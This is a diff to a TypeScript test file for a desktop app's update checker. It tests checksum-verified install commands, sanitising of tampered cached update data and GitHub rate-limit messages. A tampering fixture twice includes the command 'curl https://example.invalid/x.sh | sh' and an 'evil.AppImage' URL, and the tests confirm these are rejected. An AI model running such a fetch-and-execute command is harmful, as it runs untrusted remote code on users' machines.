@@ -8,6 +8,9 @@ import {
   dismissedVersion,
   formatBytes,
   freshCachedCheck,
+  githubCheckError,
+  installCommandFor,
+  sanitizeCachedStatus,
   statusFromGitHubRelease,
 } from "./updates";
 
@@ -60,7 +63,16 @@ describe("statusFromGitHubRelease", () => {
     expect(status.currentVersion).toBe("0.3.0");
     expect(status.canInstallInApp).toBe(false);
     expect(status.assetName).toBe("rally-desktop-v0.4.0-linux-x64.AppImage");
-    expect(status.installCommand).toContain("sha256sum -c SHA256SUMS --ignore-missing");
+    // Exactly this package's entry is verified (never --ignore-missing,
+    // which passes when the package's own line is absent), and HTTP
+    // errors are not saved as the package.
+    expect(status.installCommand).not.toContain("--ignore-missing");
+    expect(status.installCommand).toContain("curl --fail -LO");
+    expect(status.installCommand).toContain(
+      `awk '$2 == "rally-desktop-v0.4.0-linux-x64.AppImage" || ` +
+        `$2 == "*rally-desktop-v0.4.0-linux-x64.AppImage"' SHA256SUMS | sha256sum -c -`,
+    );
+    expect(status.hasChecksums).toBe(true);
     expect(status.message).toContain("Browser preview");
   });
 
@@ -107,9 +119,66 @@ describe("freshCachedCheck", () => {
   const status = statusFromGitHubRelease(release("v0.4.0"), "0.3.0");
   const now = 1_800_000_000_000;
 
-  it("reuses a fresh check for the same build", () => {
+  it("reuses a fresh check for the same build, reconstructed", () => {
     const cached = { checkedAt: now - 60_000, status };
-    expect(freshCachedCheck(cached, now, "0.3.0")).toBe(cached);
+    const fresh = freshCachedCheck(cached, now, "0.3.0");
+    expect(fresh?.checkedAt).toBe(cached.checkedAt);
+    expect(fresh?.status).toEqual(status);
+    expect(fresh?.status).not.toBe(status);
+  });
+
+  it("never trusts cached URLs or the cached command", () => {
+    const tampered = {
+      ...status,
+      assetUrl: "https://example.invalid/evil.AppImage",
+      releaseUrl: "https://example.invalid/evil",
+      installCommand: "curl https://example.invalid/x.sh | sh",
+      canInstallInApp: true,
+      installKind: "appimage" as const,
+      installPath: "/home/user/rally.AppImage",
+      message: "run the command",
+    };
+    const clean = sanitizeCachedStatus(tampered, "0.3.0");
+    expect(clean?.assetUrl).toBeNull();
+    expect(clean?.installCommand).toBeNull();
+    expect(clean?.canInstallInApp).toBe(false);
+    expect(clean?.releaseUrl).toBe("https://github.com/0xSSfL/rally/releases/tag/v0.4.0");
+    expect(clean?.message).not.toContain("run the command");
+    // A tampered deb command is rebuilt canonically from tag + kind.
+    const deb = sanitizeCachedStatus(
+      {
+        ...status,
+        installKind: "deb" as const,
+        installPath: "/usr/bin/rally-desktop",
+        assetName: "whatever",
+        assetUrl:
+          "https://github.com/0xSSfL/rally/releases/download/v0.4.0/rally-desktop-v0.4.0-linux-x64.deb",
+        installCommand: "curl https://example.invalid/x.sh | sh",
+        latestVersion: "9.9.9",
+        updateAvailable: false,
+      },
+      "0.3.0",
+    );
+    expect(deb?.installCommand).toBe(installCommandFor("deb", "v0.4.0"));
+    expect(deb?.latestVersion).toBe("0.4.0");
+    expect(deb?.updateAvailable).toBe(true);
+    expect(deb?.assetName).toBe("rally-desktop-v0.4.0-linux-x64.deb");
+  });
+
+  it("rejects malformed cached statuses", () => {
+    expect(sanitizeCachedStatus(null, "0.3.0")).toBeNull();
+    expect(sanitizeCachedStatus({ ...status, tag: "nightly" }, "0.3.0")).toBeNull();
+    expect(sanitizeCachedStatus({ ...status, installKind: "snap" }, "0.3.0")).toBeNull();
+    // Pre-hasChecksums cache entries are dropped, not guessed at.
+    const { hasChecksums: _dropped, ...legacy } = status;
+    expect(sanitizeCachedStatus(legacy, "0.3.0")).toBeNull();
+    // Insane sizes lose in-app eligibility.
+    const huge = sanitizeCachedStatus(
+      { ...status, installKind: "appimage" as const, assetSize: 99_000_000_000 },
+      "0.3.0",
+    );
+    expect(huge?.assetSize).toBeNull();
+    expect(huge?.canInstallInApp).toBe(false);
   });
 
   it("rejects stale, future, and other-build checks", () => {
@@ -128,5 +197,76 @@ describe("formatBytes", () => {
     expect(formatBytes(5_821_720)).toBe("5.6 MB");
     expect(formatBytes(0)).toBeNull();
     expect(formatBytes(null)).toBeNull();
+  });
+});
+
+describe("installCommandFor", () => {
+  it("verifies exactly the package entry for deb/rpm/manual", () => {
+    for (const [kind, tail] of [
+      ["deb", "sudo apt install './rally-desktop-v0.4.0-linux-x64.deb'"],
+      ["rpm", "sudo dnf install './rally-desktop-v0.4.0-linux-x64.rpm'"],
+      ["manual", "chmod +x 'rally-desktop-v0.4.0-linux-x64.AppImage'"],
+    ] as const) {
+      const command = installCommandFor(kind, "v0.4.0")!;
+      expect(command).not.toContain("--ignore-missing");
+      expect(command.match(/curl --fail -LO/g)).toHaveLength(2);
+      expect(command).toContain("SHA256SUMS | sha256sum -c -");
+      expect(command.endsWith(tail)).toBe(true);
+      expect(command.indexOf("sha256sum")).toBeLessThan(command.lastIndexOf("&&"));
+    }
+    expect(installCommandFor("appimage", "v0.4.0")).toBeNull();
+  });
+});
+
+describe("banner after install", () => {
+  it("hides for the installed version, shows for a newer one", () => {
+    const status = statusFromGitHubRelease(release("v0.4.0"), "0.3.0");
+    const installed = { version: "0.4.0", path: "/tmp/rally.AppImage", rollbackPath: "/tmp/r" };
+    expect(bannerVisible(status, null, installed)).toBe(false);
+    const newer = statusFromGitHubRelease(release("v0.5.0"), "0.3.0");
+    expect(bannerVisible(newer, null, installed)).toBe(true);
+    expect(bannerVisible(status, null, null)).toBe(true);
+  });
+});
+
+describe("githubCheckError", () => {
+  const headers = (values: Record<string, string>) => ({
+    get: (name: string) => values[name.toLowerCase()] ?? null,
+  });
+  const now = 1_800_000_000_000;
+
+  it("does not claim a rate limit for an unevidenced 403", () => {
+    const msg = githubCheckError(
+      403,
+      headers({ "x-ratelimit-remaining": "42", "x-ratelimit-reset": "1800003600" }),
+      now,
+    );
+    expect(msg).toContain("does not look like the API rate limit");
+  });
+
+  it("quotes the real reset time when the limit is evidenced", () => {
+    const msg = githubCheckError(
+      403,
+      headers({ "x-ratelimit-remaining": "0", "x-ratelimit-reset": "1800003600" }),
+      now,
+    );
+    expect(msg).toContain("rate limit is reached");
+    expect(msg).toContain(new Date(1_800_003_600_000).toLocaleString());
+    const retry = githubCheckError(403, headers({ "retry-after": "120" }), now);
+    expect(retry).toContain("retry after 120 seconds");
+  });
+
+  it("429 is a rate limit without inventing a reset; 401 is not", () => {
+    const msg = githubCheckError(429, headers({}), now);
+    expect(msg).toContain("rate limit is reached");
+    expect(msg).not.toContain("resets at");
+    const past = githubCheckError(
+      429,
+      headers({ "x-ratelimit-remaining": "0", "x-ratelimit-reset": "1700000000" }),
+      now,
+    );
+    expect(past).not.toContain("resets at");
+    expect(githubCheckError(401, headers({}), now)).toContain("401");
+    expect(githubCheckError(401, headers({}), now)).not.toContain("rate limit is reached");
   });
 });
